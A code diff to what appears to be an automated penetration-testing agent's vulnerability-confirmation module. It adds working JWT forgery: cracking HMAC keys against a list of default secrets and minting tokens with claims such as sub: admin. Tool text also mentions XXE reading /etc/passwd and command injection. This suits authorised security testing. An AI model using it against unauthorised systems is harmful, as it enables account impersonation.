@@ -13,6 +13,8 @@ IDOR needs two identities and rejects a login page that returns 200). A miss is 
 from __future__ import annotations
 
 import base64
+import hashlib
+import hmac
 import json
 import re
 import uuid
@@ -62,10 +64,9 @@ def similarity(a: str, b: str) -> float:
 
 
 def differs(a: Resp, b: Resp) -> bool:
-    if a.status != b.status:
-        return True
-    la, lb = len(a.text), len(b.text)
-    return abs(la - lb) / max(la, lb, 1) >= LENGTH_RATIO
+    """Status, length, or at least a few words differ (a response of near-identical length but different content, e.g. one JSON record swapped for another with the same
+    field lengths, is still different; length alone missed this on a real target)."""
+    return _differs_by(a, b, LENGTH_RATIO)
 
 
 def reflection(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
@@ -454,8 +455,70 @@ def jwt_signature_not_verified(send: Callable[[str], Resp], token: str, repeats:
     return OracleResult("not_confirmed", "jwt_forged_token_accepted", "none of the three forged tokens was accepted")
 
 
+# A short list of signing keys seen as literal defaults or examples in tutorials and starter code (CWE-321, hard-coded cryptographic key): public, well-known strings, not
+# a wordlist copied from any one source. Distinct from `jwt_signature_not_verified`: here the signature IS checked, against a key weak enough to be in this list.
+_WEAK_JWT_KEYS = ["secret", "secretkey", "your-256-bit-secret", "changeme", "password", "random", "testing", "jwt_secret", "jwt-secret", "mysecretkey", "supersecret",
+                  "notasecret", "development", "dev", "key", "1234567890", "qwerty", "admin", "flask", "django-insecure", "this-is-a-secret"]
+_HMAC_ALGS = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}
+
+
+def _crack_hmac_key(token: str) -> str | None:
+    """The key from `_WEAK_JWT_KEYS` that reproduces this token's HMAC signature, or None. Only HS256/384/512 are tried; `alg: none` or an asymmetric algorithm is a
+    different weakness (`jwt_signature_not_verified` covers `none`)."""
+    parts = token.split(".")
+    if len(parts) != 3 or not all(parts[:2]):
+        return None
+    try:
+        header = json.loads(_b64d(parts[0]))
+    except (ValueError, json.JSONDecodeError):
+        return None
+    algo = _HMAC_ALGS.get(header.get("alg"))
+    if algo is None:
+        return None
+    msg, sig = f"{parts[0]}.{parts[1]}".encode(), _b64d(parts[2])
+    for key in _WEAK_JWT_KEYS:
+        if hmac.compare_digest(hmac.new(key.encode(), msg, algo).digest(), sig):
+            return key
+    return None
+
+
+def _mint(token: str, key: str, claims: dict) -> str:
+    """A fresh JWT with the same header and payload as `token`, `claims` merged in (overriding any field they name), signed with `key`."""
+    h, p, _ = token.split(".")
+    header, payload = json.loads(_b64d(h)), json.loads(_b64d(p))
+    payload.update(claims)
+    h2, p2 = _b64e(json.dumps(header, separators=(",", ":")).encode()), _b64e(json.dumps(payload, separators=(",", ":")).encode())
+    sig = hmac.new(key.encode(), f"{h2}.{p2}".encode(), _HMAC_ALGS[header["alg"]]).digest()
+    return f"{h2}.{p2}.{_b64e(sig)}"
+
+
+def jwt_weak_key_forgery(send: Callable[[str], Resp], token: str, claims: dict, repeats: int = REPEATS) -> OracleResult:
+    """`send(token)`; `token` a real JWT this identity holds; `claims` fields to change in its payload (e.g. `{"sub": "admin"}`) to claim an identity never authenticated as.
+    Cracks the token's HMAC signing key against a short list of default/example keys (CWE-321); if found, mints a token with `claims` applied, signed with the cracked key.
+    The real token must be accepted (2xx) and a garbage token answered differently, else the endpoint does not check tokens at all. Confirmed when the forged token is
+    accepted like the real one and unlike the garbage one, AND the response changes because of the forged claims (else forging proved nothing new), every time: the
+    signature was checked against a key short enough to guess, not one only the server could know."""
+    key = _crack_hmac_key(token)
+    if key is None:
+        return OracleResult("not_confirmed", "jwt_weak_key_forged", "the signing key is not one of a short list of default or example keys")
+    real, junk = send(token), send("secai.invalid.token")
+    if not 200 <= real.status < 300:
+        return OracleResult("not_confirmed", "jwt_weak_key_forged", f"the real token was not accepted at this endpoint (status {real.status})")
+    if not differs(real, junk):
+        return OracleResult("not_confirmed", "jwt_weak_key_forged", "a garbage token is answered like the real one: the endpoint does not depend on the token")
+    forged = _mint(token, key, claims)
+    for _ in range(repeats):
+        r = send(forged)
+        if not (200 <= r.status < 300) or not differs(junk, r) or not differs(real, r):
+            return OracleResult("not_confirmed", "jwt_weak_key_forged", f"a token forged with the cracked key {key!r} and claims {claims} was not accepted, "
+                                "or answered exactly like the real token (forging it changed nothing to prove)")
+    return OracleResult("confirmed", "jwt_weak_key_forged",
+                        f"the signing key is {key!r} (one of a short list of default or example keys); a token forged with it and claims {claims} was accepted and "
+                        f"answered differently from both the real token and a garbage one, {repeats}/{repeats} times")
+
+
 KINDS = ("reflection", "sql_boolean", "cross_identity_read", "template_injection", "open_redirect", "path_traversal", "command_injection", "xxe", "xpath_injection", "ssrf",
-         "jwt_signature_not_verified")
+         "jwt_signature_not_verified", "jwt_weak_key_forgery")
 
 
 def oracle_tool(http):
@@ -506,6 +569,12 @@ def oracle_tool(http):
                 raise ValueError("jwt_signature_not_verified needs token (a JWT you got from a login response) and path (an endpoint that needs it)")
             header, scheme = str(args.get("header", "Authorization")), str(args.get("scheme", "Bearer"))
             res = jwt_signature_not_verified(lambda t: call(who, method, path, {}, ids, {header: f"{scheme} {t}".strip()}), token)
+        elif kind == "jwt_weak_key_forgery":
+            token, claims = str(args.get("token", "")), args.get("claims")
+            if not token or not isinstance(claims, dict) or not claims:
+                raise ValueError("jwt_weak_key_forgery needs token (a JWT you got from a login response), path, and claims (a JSON object, e.g. {\"sub\": \"admin\"})")
+            header, scheme = str(args.get("header", "Authorization")), str(args.get("scheme", "Bearer"))
+            res = jwt_weak_key_forgery(lambda t: call(who, method, path, {}, ids, {header: f"{scheme} {t}".strip()}), token, claims)
         elif kind == "cross_identity_read":
             ctrl = str(args.get("control_path", ""))
             if not other or not ctrl:
@@ -525,10 +594,13 @@ def oracle_tool(http):
                 "command_injection (param reaches a shell: an injected arithmetic expression is evaluated and its product comes back), "
                 "xxe (param takes an XML document and a parser resolves external entities: /etc/passwd content comes back), xpath_injection (like sql_boolean, XPath conditions), "
                 "ssrf (param takes a URL the server fetches: needs port, the target's own port; home_path = its front page), jwt_signature_not_verified (token = a JWT from a login response, "
-                "path = an endpoint that needs it, header/scheme if not Authorization: Bearer). "
+                "path = an endpoint that needs it, header/scheme if not Authorization: Bearer). jwt_weak_key_forgery (like jwt_signature_not_verified, but the key IS checked: "
+                "cracks it against a short list of default/example keys and mints a token with claims changed, e.g. {\"sub\": \"admin\"}, to claim an identity never "
+                "authenticated as; needs token, path, claims). "
                 "A confirmed result makes a finding that cites its request_ids `exploited`; not_confirmed is not proof of safety. Costs 4 to 25 requests.",
                 _schema(kind={"type": "string", "enum": list(KINDS)}, path={"type": "string"}, param={"type": "string", "optional": True},
                         method={"type": "string", "enum": ["GET", "POST"], "optional": True}, base_value={"type": "string", "optional": True},
                         identity={"type": "string", "optional": True}, other_identity={"type": "string", "optional": True},
                         control_path={"type": "string", "optional": True}, port={"type": "string", "optional": True}, home_path={"type": "string", "optional": True},
-                        token={"type": "string", "optional": True}, header={"type": "string", "optional": True}, scheme={"type": "string", "optional": True}), handler)
+                        token={"type": "string", "optional": True}, header={"type": "string", "optional": True}, scheme={"type": "string", "optional": True},
+                        claims={"type": "object", "optional": True}), handler)
